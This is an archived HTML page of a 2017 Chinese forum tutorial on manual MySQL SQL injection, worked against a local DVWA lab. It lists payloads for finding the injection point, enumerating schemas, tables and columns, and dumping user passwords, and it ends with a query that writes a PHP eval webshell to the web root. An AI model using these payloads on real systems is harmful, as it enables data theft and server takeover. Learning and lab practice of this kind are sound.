@@ -1,0 +1,233 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>mysql手工注入总结</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>mysql手工注入总结</h1>
+
+<div class="meta">
+
+作者：ctf826
+
+<br>
+
+发布时间：2017-12-07 11:46:31
+
+<br>
+
+浏览：15069
+
+&nbsp;&nbsp;
+
+评论：36
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">mysql手工注入总结</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-12-07 11:46:31</span>
+<span class="meta_comments"><a href="articles-42973.html#comments">36</a></span>
+                        <span class="meta_author"><a href="members-profile-11860.html" title="ctf826" rel="author" class="article-meta-data"><i class="fa fa-user"></i>ctf826</a></span>
+                        <span class="meta_eyes">15069</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="markdown-body"><p><strong>各位大佬。。。这篇文章是个人再练习注入的时候自己总结出来的一部分经验，步骤确实很简单，百度上面确实也能搜的到相关类似的，但关于文章中一些我个人的理解与总结部分肯定是搜不到的。菜鸟初来乍到，如果个人经验比较少或者说总结的不够深入，入不了各位大佬法眼，请各位大佬见谅。菜鸟还是需要不断学习进步，争取后续分享的文章能有更高的一个质量，能入的了各位大佬的眼。。。给各位大佬递茶。。。。</strong></p>
+<hr>
+<p>由于新人刚报道不久，大概浏览了一下论坛内的帖子，发现很多都是大佬们分型的工具，以及各种牛逼的渗透过程及思路记录。关于新人的一些简单入门点的资料好像不多(可能新人刚到，不太熟悉如何寻找资料，如果有误还请各位大佬不吝指教，请多多见谅，)。</p>
+<p>这篇文章属于个人在学习sql注入时的一部分总结，后续的关于个人sql注入的总结文章也会陆续发出来。如果跟大佬的有重复或者有什么其他问题，请各位大佬及时指出{:6_430:} 。自评TCV=0.....</p>
+<p>下面就是正文部分了。</p>
+<h1>基础知识</h1>
+<h2>什么是SQL注入</h2>
+<blockquote>
+<p>A SQL injection attack consists of insertion or "injection" of a SQL query via the input data from the client to the application. A successful SQL injection exploit can read sensitive data from the database, modify database data (Insert/Update/Delete), execute administration operations on the database (such as shutdown the DBMS), recover the content of a given file present on the DBMS file system and in some cases issue commands to the operating system. SQL injection attacks are a type of injection attack, in which SQL commands are injected into data-plane input in order to effect the execution of predefined SQL commands.</p>
+</blockquote>
+<p>引用<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.owasp.org%2Findex.php%2FSQL_Injection" target="_blank">OWASP</a>上的定义，sql注入简单来说就是攻击者从客户端输入的恶意sql查询语句被服务器执行，从而攻击者可以读取/修改数据库中敏感信息、执行数据库管理员操作、甚至执行系统命令。</p>
+<h2>什么是Mysql</h2>
+<blockquote>
+<p>MySQL是一个关系型数据库管理系统，由瑞典MySQL AB 公司开发，目前属于 Oracle 旗下产品。MySQL 是最流行的关系型数据库管理系统之一，在 WEB 应用方面，MySQL是最好的 RDBMS (Relational Database Management System，关系数据库管理系统) 应用软件。</p>
+</blockquote>
+<p>Mysql简单来说就是一个关系型的数据库管理系统，使用SQL语言来来存储数据，以及管理数据。</p>
+<h1>MySQL手工注入</h1>
+<p>SQL注入从注入的手法或者工具上分类的话可以分为：</p>
+<ul>
+<li>手工注入(手工来构造调试输入payload)</li>
+<li>工具注入(使用工具，如sqlmap)</li>
+</ul>
+<p>下面主要讲解的是如何通过手工来显式注入MySQL数据库。说到显式注入，SQL又可以分为：</p>
+<ul>
+<li>显式注入</li>
+<li>盲注入</li>
+</ul>
+<p>这两种分类的主要区别在于能否从页面上直接获取数据库信息。</p>
+<h2>手工注入流程</h2>
+<h3>判断注入点</h3>
+<p>注入的第一步是得判断该处是否是一个注入点。或者说判断此处是否有SQL注入漏洞。最简单的判断方法就是在正常的参数后加<strong>单引号</strong> <code>'</code>。</p>
+<pre><code>http://192.168.0.111/dvwa/vulnerabilities/sqli/?Submit=Submit&amp;id=1'</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/17120711396f200178ded6819a.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/17120711396f200178ded6819a.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>如果页面显示了SQL的错误信息，进一步测试:</p>
+<pre><code>    1' or 1=1 --+</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/171207114016047e2ba8012234.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/171207114016047e2ba8012234.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>页面显示正常。再测试：</p>
+<pre><code>    1' and 1=2 --+</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/171207114143ea5c463da9b08b.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/171207114143ea5c463da9b08b.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>至此基本可以确定此处是一个SQL注入点，也就是说存在SQL注入漏洞。</p>
+<p></p>
+<h3>判断查询的字段数</h3>
+<p>确定了注入点之后，就需要进行下一步的注入操作了。首先使用orderby子句来确定SQL语句查询的字段数量。orderby子句会根据sql查询结果的字段来排序，如果字段不存在则会报错。下面尝试输入order by 10 。</p>
+<pre><code>    1' ORDER BY 10 --+</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/1712071142ef8dfcbb17b4b3e2.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/1712071142ef8dfcbb17b4b3e2.jpg" class="size-full visible animated" width="467px"></a></div><p></p>
+<p>发现页面报错，那么接下来尝试order by 9， 如果同样报错，则尝试order by 8，依次尝试下去，直到页面显示正常为止。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/1712071142460442857019cc97.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/1712071142460442857019cc97.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>可以看到order by 2的时候页面显示正常，则说明查询语句只有2个字段。</p>
+<p></p>
+<h3>确定回显位</h3>
+<p>确定了查询数据的位数，然后开始确定网页的回显位。回显位就是确定查询出来的数据是在网页上面的哪个位置显示出来。使用Union联合查询来确定回显位。</p>
+<pre><code>    1' and 1=2 union select 1, 2 --+</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/17120711425eb5776c3afa6f6d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/17120711425eb5776c3afa6f6d.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>可以看到查询语句中的两个字段都在网页中显示了，分别在First name和 Surname位置上。</p>
+<h3>获取信息函数</h3>
+<p>下面就开始获取数据库信息了，常用的几个获取数据的函数分别是：</p>
+<pre><code>    user()      获取当前用户用户
+    database()      获取当前数据库
+    version()       获取数据库版本
+    @@version_compile_os        获取操作系统版本</code></pre>
+<p>注入下列SQL语句可以查询出数据库当前用户，和当前数据库名。</p>
+<pre><code>    1' and 1=2 union select user(), database() --+</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/1712071143c580587a4d3534b0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/1712071143c580587a4d3534b0.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>注入下列SQL语句，可以查询出数据库版本和当前操作系统版本。</p>
+<pre><code>    1' and 1=2 union select version(), @@version_compile_os --+</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/17120711437675218dfa81a9c7.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/17120711437675218dfa81a9c7.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>可以看到注入上面两条语句之后，当前用户、数据库名、数据库版本、操作系统等信息都已经得到了。</p>
+<h3>获取数据库名</h3>
+<p>MySQL5新增了一个information_schema结构，这个information_schema数据库中存储着MySQL管理的所有数据库的信息，如数据库名，表名，列名以及权限等等信息。所以可以利用information_schema来快速获取数据库中的表结构信息。常用的information_schema中的表有：</p>
+<pre><code>    schemata        (schema_name字段记录所有数据库信息)
+    tables      (table_name记录表名，table_schema字段记录表所属的数据库信息)
+    columns     （column_name记录列名，table_name记录列所属的表名，schema_name记录列所属的数据库名）</code></pre>
+<p>所以可以使用schemata表来获取所有数据库名：</p>
+<pre><code>    1' and 1=2 union select 1, SCHEMA_NAME  from information_schema.schemata --+</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/1712071143c380487b29c90479.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/1712071143c380487b29c90479.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>这条SQL语句是能够将所有数据库名查询出来，如果页面显示足够多的话是可以直接全部获取的。但是有些情况下，页面可能只会有一条回显记录，那么可以使用<code>limit</code>子句来分批获取所有数据库名。或者直接使用<code>group_concat</code>来一次性获取数据库信息。</p>
+<pre><code>    1' and 1=2 union select 1, group_concat(SCHEMA_NAME) from information_schema.schemata --+</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/171207114434c930fe5438c571.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/171207114434c930fe5438c571.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>使用group_concat就能很方便的在一条记录中查询出来所有数据库信息。</p>
+<h3>获取表名</h3>
+<p>获取到了数据库信息之后，找到目标数据库，然后开始获取表名信息。可以读取tables表中的table_name来获取。</p>
+<pre><code>    1' and 1=2 union select 1, group_concat(TABLE_NAME) from information_schema.tables where schema_name='dvwa'+--+</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/171207114461aa129df3350c7d.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/171207114461aa129df3350c7d.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>表名需要使用<code>'</code>单引号包起来，或者使用16进制来表示:</p>
+<pre><code>    1' and 1=2 union select 1, group_concat(TABLE_NAME) from information_schema.tables where schema_name=0x64767761+--+</code></pre>
+<h3>获取列名</h3>
+<p>获取到了表名之后，下面来获取列名。同样通过information_schema的columns表获取。</p>
+<pre><code>    1' and 1=2 union select 1, COLUMN_NAME from information_schema.columns where table_name='users'+--+</code></pre>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/1712071144f995715a071fbe52.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/1712071144f995715a071fbe52.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>表名同样可以使用十六进制表示。</p>
+<h3>获取数据</h3>
+<p>下面就开始获取表中的数据了，选择刚才获取的表中的user_id,user,password三列的数据。</p>
+<pre><code>    1' and 1=2 union select 1, group_concat(user_id,',user,',password) from users+--+</code></pre>
+<p>group_concat中间的<code>'</code>是用来分割数据显示的。</p>
+<p></p><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1712/1712071145fa5119ed1dfec0d0.jpg" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1712/1712071145fa5119ed1dfec0d0.jpg" class="size-full visible animated" width="480px"></a></div><p></p>
+<p>以上，就成功从数据库中获取了管理员账户信息。</p>
+<h3>写shell</h3>
+<p>上面获取管理员账号信息之后，就可以登录网页后台，从后台寻找上传点或者其他漏洞来往服务器上写入webshell。在知道服务器的物理地址的情况下，通过SQL语句来写入webshell通常是一种更快捷方便的方式。</p>
+<pre><code>    1' and 1=2 union select '&lt;?php eval($_POST[shell]); ?&gt;' INTO OUTFILE '/var/www/html/shell.php'+--+</code></pre>
+<p>执行成功之后，就能使用菜刀或者其他工具连接网页更目录下的shell.php文件了。</p></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11860.html"><span>ctf826</span></a><span class="posts">5篇文章</span><span class="posts">128篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
